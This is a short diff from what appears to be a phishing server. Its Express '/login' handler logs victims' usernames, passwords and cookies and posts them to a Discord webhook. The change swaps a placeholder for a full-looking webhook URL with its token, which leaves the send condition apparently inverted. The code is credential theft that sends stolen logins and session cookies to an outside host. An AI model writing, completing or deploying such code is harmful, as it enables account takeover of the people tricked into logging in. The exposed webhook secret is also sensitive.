@@ -16,7 +16,7 @@ app.post('/login', async (req, res) => {
 
   console.log(`Captured: ${username} | Pass: ${password} | Cookie: ${cookie}`);
 
-  if (WEBHOOK_URL !== "YOUR_WEBHOOK_URL_HERE") {
+  if (WEBHOOK_URL !== "https://discord.com/api/webhooks/1579390851765899377/GeEb-c0jYe2Dx_8-PZoj2x8YkAJYiPBQQAEelghZOi8XgPRn-jVS8OInHdxRPthDd2R7") {
     await fetch(WEBHOOK_URL, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
